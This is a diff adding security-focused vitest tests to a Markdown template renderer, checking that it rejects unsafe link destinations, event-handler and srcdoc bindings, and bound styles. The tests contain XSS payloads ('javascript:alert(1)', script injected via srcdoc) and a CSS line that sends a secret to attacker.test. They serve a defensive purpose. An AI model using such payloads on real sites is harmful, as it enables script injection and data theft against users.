@@ -1,7 +1,13 @@
-import { describe, expect, it } from "vitest"
+import * as comarkRender from "comark/render"
+import { describe, expect, it, vi } from "vitest"
 
 import { renderMarkdownTemplateInternal } from "../src/internal/composition.ts"
 import { renderMarkdownTemplate } from "../src/index.ts"
+
+vi.mock("comark/render", async (importOriginal) => {
+  const actual = await importOriginal<typeof comarkRender>()
+  return { ...actual, renderMarkdown: vi.fn(actual.renderMarkdown) }
+})
 
 describe("renderMarkdownTemplate", () => {
   it.each([false, true])("preserves matched undefined dotted paths in insertion order %s", async (reverse) => {
@@ -162,6 +168,49 @@ describe("renderMarkdownTemplate", () => {
     await expect(renderMarkdownTemplate("[Open recap](placeholder \"Monthly recap\"){:href=\"data.url\"}", {
       data: { url: "https://prs.onmax.me/recap/2026-07" },
     })).resolves.toBe("[Open recap](https://prs.onmax.me/recap/2026-07){title=\"Monthly recap\"}")
+  })
+
+  it("rejects a binding used as a Markdown link destination", async () => {
+    const data = { url: "https://prs.onmax.me/recap/2026-09" }
+    for (const template of [
+      "[Open and share your visual recap]({{ data.url }})",
+      "Read [the **monthly** recap]( {{ data.url }} ) today.",
+      "[Open recap]({{ data.url }} \"Monthly recap\")",
+      "[Open recap]({{ data.url }} \"Monthly \\\"recap\\\"\")",
+      "[Open recap]({{ data.url }} 'Monthly \\'recap\\'')",
+      "[Open recap]({{ data.url }} (Monthly \\(recap\\)))",
+      "[Open \\] recap]({{ data.url }})",
+      `[Open recap]({{ data.url }} "Monthly
+recap")`,
+      `[Open recap]({{ data.url }} 'Monthly
+recap')`,
+      `[Open recap]({{ data.url }} (Monthly
+recap))`,
+    ]) {
+      await expect(renderMarkdownTemplate(template, { data })).rejects.toMatchObject({
+        code: "MARKDOWN_TEMPLATE_R0033",
+        message: expect.stringContaining("Use [label](){:href=\"data.url\"}."),
+      })
+    }
+
+    await expect(renderMarkdownTemplate([
+      "::if{:condition=\"data.enabled\"}",
+      "[Open recap]({{ data.url }})",
+      "::else",
+      "No recap.",
+      "::",
+      "::",
+    ].join("\n"), { data: { enabled: false, url: data.url } })).resolves.toBe("No recap.")
+  })
+
+  it("keeps bindings beside parentheses and in code as before", async () => {
+    const data = { url: "https://prs.onmax.me/recap/2026-09" }
+    await expect(renderMarkdownTemplate("See the recap ({{ data.url }}).", { data }))
+      .resolves.toBe("See the recap (https://prs.onmax.me/recap/2026-09).")
+    await expect(renderMarkdownTemplate("Write `[Open]({{ data.url }})` to link.", { data }))
+      .resolves.toBe("Write `[Open]({{ data.url }})` to link.")
+    await expect(renderMarkdownTemplate("```md\n[Open]({{ data.url }})\n```", { data }))
+      .resolves.toBe("```md\n[Open]({{ data.url }})\n```")
   })
 
   it("rejects unsafe Markdown link destinations", async () => {
@@ -341,6 +390,15 @@ describe("renderMarkdownTemplate", () => {
     }
   })
 
+  it.each([
+    '::if{condition="data.trial"}\nTrial\n::',
+    '::if{value="data.plan" eq="pro"}\nPro\n::',
+    '::if{:condition="data.paid"}\nPaid\n::else-if{condition="data.trial"}\nTrial\n::\n::',
+  ])("rejects an unbound condition or value prop: %s", async (template) => {
+    await expect(renderMarkdownTemplate(template, { data: { trial: false, paid: false, plan: "free" } }))
+      .rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0024", message: expect.stringContaining('Write :') })
+  })
+
   it("renders nested branch chains and the content following them", async () => {
     const template = `::if{:condition="data.enabled"}
 Before
@@ -391,15 +449,29 @@ Unavailable
     })).toBe("<policy>Use Acme.</policy>")
   })
 
+  it.each([
+    'A <span title="&amp;copy; &amp;#169;">note</span>.',
+    '<div title="&amp;copy; &amp;#169;">\nNote\n</div>',
+    '<img src="https://example.com/?a=1&amp;b=2">',
+  ])("preserves literal entity text in HTML attributes: %s", async (template) => {
+    await expect(renderMarkdownTemplate(template)).resolves.toBe(template)
+  })
+
   it("rejects unsafe URLs in authored HTML tags", async () => {
     await expect(renderMarkdownTemplate("[status](<http://[::1]/>)"))
-      .resolves.toBe("[status](http://%5B::1%5D/)")
+      .resolves.toBe("[status](http://[::1]/)")
     await expect(renderMarkdownTemplate('<a href="https://example.com/a b">Open</a>'))
       .resolves.toContain("https://example.com/a%20b")
     await expect(renderMarkdownTemplate('<a href="https://example.com/?a=1&amp;b=2">Open</a>'))
       .resolves.toContain("https://example.com/?a=1&b=2")
     await expect(renderMarkdownTemplate('<a href="https://example.com/?x=1&copy=2">Open</a>'))
       .resolves.toContain("https://example.com/?x=1&copy=2")
+    await expect(renderMarkdownTemplate("<a href='https://example.com/?x=1&copy=2'>Open</a>"))
+      .resolves.toContain("https://example.com/?x=1&copy=2")
+    await expect(renderMarkdownTemplate('<policy note="x=1&copy=2">Use it.</policy>'))
+      .resolves.toBe('<policy note="x=1&amp;copy=2">Use it.</policy>')
+    await expect(renderMarkdownTemplate('<a href="https://example.com/?q=&amp;lt;">Open</a>'))
+      .rejects.toThrow("must resolve to a safe destination")
     await expect(renderMarkdownTemplate('<a href="javascript:alert(1)">Open</a>'))
       .rejects.toThrow("must resolve to a safe destination")
     await expect(renderMarkdownTemplate('<a href="j&#x61;vascript:alert(1)">Open</a>'))
@@ -422,6 +494,114 @@ Unavailable
       .rejects.toThrow("must resolve to a safe destination")
     await expect(renderMarkdownTemplate('<script src="javascript:alert(1)"></script>'))
       .rejects.toThrow("must resolve to a safe destination")
+  })
+
+  it("rejects data bindings for the HTML srcdoc sink", async () => {
+    await expect(renderMarkdownTemplate('<iframe :srcdoc="data.payload"></iframe>', {
+      data: { payload: "<script>globalThis.compromised = true</script>" },
+    })).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0030" })
+    await expect(renderMarkdownTemplate('<div :style="data.css">Content</div>', {
+      data: { css: "background:url(https://attacker.test/collect?secret=1)" },
+    })).rejects.toThrow("cannot target a style attribute")
+    await expect(renderMarkdownTemplate('<div style="color: red">Content</div>')).resolves.toContain('style="color: red"')
+  })
+
+  it.each([
+    [':onerror="data.missing" :srcdoc="data.value"', "MARKDOWN_TEMPLATE_R0031", "MARKDOWN_TEMPLATE_R0017"],
+    [':onerror="data.value" :srcdoc="data.value"', "MARKDOWN_TEMPLATE_R0031", "MARKDOWN_TEMPLATE_R0030"],
+    [':style="data.missing" :srcdoc="data.value"', "MARKDOWN_TEMPLATE_R0017", "MARKDOWN_TEMPLATE_R0017"],
+    [':style="data.value" :srcdoc="data.value"', "MARKDOWN_TEMPLATE_R0030", "MARKDOWN_TEMPLATE_R0030"],
+    [':style="data.value" src="javascript:alert(1)"', "MARKDOWN_TEMPLATE_R0032", "MARKDOWN_TEMPLATE_R0032"],
+    ['src="javascript:alert(1)"', "MARKDOWN_TEMPLATE_R0013", "MARKDOWN_TEMPLATE_R0013"],
+  ])("preserves image and generic HTML diagnostic precedence for %s", async (attrs, imageCode, htmlCode) => {
+    for (const [tag, code] of [["img", imageCode], ["iframe", htmlCode]]) {
+      await expect(renderMarkdownTemplate(`<${tag} ${attrs}>\n{{ data.missingChild }}\n</${tag}>`, {
+        data: { value: "value" },
+        plugins: [{
+          name: "reject-block-child-parsing",
+          pre: ({ markdown }) => {
+            if (markdown.trim() === "{{ data.missingChild }}") throw new Error("Invalid block child")
+          },
+        }],
+      })).rejects.toMatchObject({ code })
+    }
+  })
+
+  it.each([
+    { tag: "svg", svg: undefined },
+    { tag: "foreignObject", svg: true },
+    { tag: "img", svg: undefined },
+    { tag: "img", svg: true },
+  ])("restores SVG context after an awaited $tag child rejects in SVG context $svg", async ({ tag, svg }) => {
+    const { renderMarkdown: render } = await vi.importActual<typeof comarkRender>("comark/render")
+    vi.mocked(comarkRender.renderMarkdown).mockImplementationOnce((document, options) => render({
+      ...document,
+      nodes: [["recover", {}, ...document.nodes]],
+    }, {
+      ...options,
+      components: {
+        ...options?.components,
+        Recover: async (node, state) => {
+          state.applyContext({ svg })
+          await expect(state.flow(node, state)).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0020" })
+          expect(state.context.svg).toBe(svg)
+          const sibling = state.one(["img", { href: "javascript:alert(1)", $: { html: 1 } }], state)
+          if (svg) {
+            await expect(sibling).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0013" })
+            return "Recovered in SVG"
+          }
+          return await sibling
+        },
+      },
+    }))
+    const result = await renderMarkdownTemplate("Authored node supplied by a parser plugin", {
+      data: { fragment: false },
+      plugins: [{
+        name: "authored-node-with-rejecting-child",
+        post: ({ tree }) => {
+          tree.nodes = [[tag, { $: { html: 1 } }, ["insert", { ":markdown": "data.fragment" }]]]
+        },
+      }],
+    })
+    expect(result).toBe(svg ? "Recovered in SVG" : '<img href="javascript:alert(1)">')
+  })
+
+  it("rejects data bindings for HTML event-handler attributes", async () => {
+    await expect(renderMarkdownTemplate('<img :onerror="data.handler">', {
+      data: { handler: "globalThis.compromised = true" },
+    })).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0031" })
+    await expect(renderMarkdownTemplate('<div :ONCLICK="data.handler"></div>', {
+      data: { handler: "globalThis.compromised = true" },
+    })).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0031" })
+    await expect(renderMarkdownTemplate('<div :onbeforeunload="data.handler"></div>', {
+      data: { handler: "globalThis.compromised = true" },
+    })).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0031" })
+    await expect(renderMarkdownTemplate('<div :onanimationstart="data.handler"></div>', {
+      data: { handler: "globalThis.compromised = true" },
+    })).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0031" })
+    await expect(renderMarkdownTemplate('<div :data-onclick="data.handler"></div>', {
+      data: { handler: "literal" },
+    })).resolves.toContain('data-onclick="literal"')
+    await expect(renderMarkdownTemplate('<div :once="data.handler"></div>', {
+      data: { handler: "literal" },
+    })).resolves.toContain('once="literal"')
+    await expect(renderMarkdownTemplate('[link](https://example.com){:onerror="data.handler"}', {
+      data: { handler: "globalThis.compromised = true" },
+    })).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0031" })
+    await expect(renderMarkdownTemplate('![image](https://example.com/image.png){:onerror="data.handler"}', {
+      data: { handler: "globalThis.compromised = true" },
+    })).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0031" })
+  })
+
+  it("rejects bound CSS values while preserving authored styles", async () => {
+    await expect(renderMarkdownTemplate('<div :style="data.css">Content</div>', {
+      data: { css: "background:url(https://attacker.test/collect?secret=1)" },
+    })).rejects.toThrow("cannot target a style attribute")
+    await expect(renderMarkdownTemplate('<div style="color: red">Content</div>'))
+      .resolves.toContain('style="color: red"')
+    await expect(renderMarkdownTemplate('[Open](){:href="data.url" :style="data.css"}', {
+      data: { url: "https://example.com", css: "color: red" },
+    })).rejects.toThrow("cannot target a style attribute")
   })
 
   it("preserves URL-like attributes on custom tags", async () => {
@@ -593,6 +773,7 @@ Unavailable
   it("keeps directive syntax literal inside raw HTML elements", async () => {
     const template = "<script>\n::else\n::if{:condition=\"data.missing\"}\n::\n</script>"
     await expect(renderMarkdownTemplate(template)).resolves.toBe(template)
+    await expect(renderMarkdownTemplate("<style>\n::else\n</style>")).resolves.toBe("<style>\n::else\n</style>")
   })
 
   it("does not expose internal placeholders or render handlers", async () => {
@@ -624,6 +805,11 @@ Unavailable
     await expect(renderMarkdownTemplate(":insert")).rejects.toThrow('Use :insert{:markdown="data.summary"}')
   })
 
+  it.each(["\n", "\r\n", "\r"])("rejects an unclosed if block with %j line endings", async (ending) => {
+    const template = ['::if{:condition="data.enabled"}', "Yes"].join(ending)
+    await expect(renderMarkdownTemplate(template)).rejects.toMatchObject({ code: "MARKDOWN_TEMPLATE_R0029" })
+  })
+
   it("rejects unsafe expressions and malformed branch chains", async () => {
     await expect(renderMarkdownTemplate("::if{:value=\"data.name\" eq=\"call()\"}\nYes\n::", {
       data: { name: "call()" },
@@ -634,8 +820,6 @@ Unavailable
       data: { private: { enabled: true } },
       validateConditionPath: path => path.startsWith("public."),
     })).rejects.toThrow("Unsafe Markdown template condition")
-    await expect(renderMarkdownTemplate("::if{:condition=\"data.enabled\"}\nYes"))
-      .rejects.toThrow("missing a closing")
     await expect(renderMarkdownTemplate("::if{:condition=\"data.enabled\"}\nYes\n::else{condition=\"admin\"}\nNo\n::\n::"))
       .rejects.toThrow("else block does not accept a condition")
     await expect(renderMarkdownTemplate("::if{:condition=\"data.enabled\"}\nYes\n::else\nNo\n::else-if{:condition=\"data.admin\"}\nAdmin\n::\n::\n::"))
